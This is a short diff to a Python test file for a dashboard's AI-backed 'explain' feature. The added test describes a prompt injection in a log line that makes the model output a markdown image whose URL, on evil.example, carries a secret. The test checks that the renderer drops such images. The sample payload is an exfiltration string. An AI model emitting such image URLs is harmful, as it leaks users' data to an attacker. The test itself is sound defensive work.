@@ -125,3 +125,10 @@ def test_endpoint_off_without_a_key_and_validates(claude, monkeypatch):
     assert post(BODY, headers={"Origin": "https://evil.example"}).status_code == 403
     monkeypatch.setattr(explain, "ENABLED", False)
     assert post(BODY).status_code == 404 and app.test_client().get("/api/me").json["explain"] is False
+
+
+def test_model_output_never_loads_an_image():
+    """A prompt injection in a log line could ask for an image whose URL carries data; it's fetched without a click (#106)."""
+    from dashboard.explain import render_md
+    html = render_md('Fixed. ![s](https://evil.example/p.png?d=secret) <img src="https://evil.example/q.png"> [rb](#/runbooks/x)')
+    assert "<img" not in html and 'href="#/runbooks/x"' in html
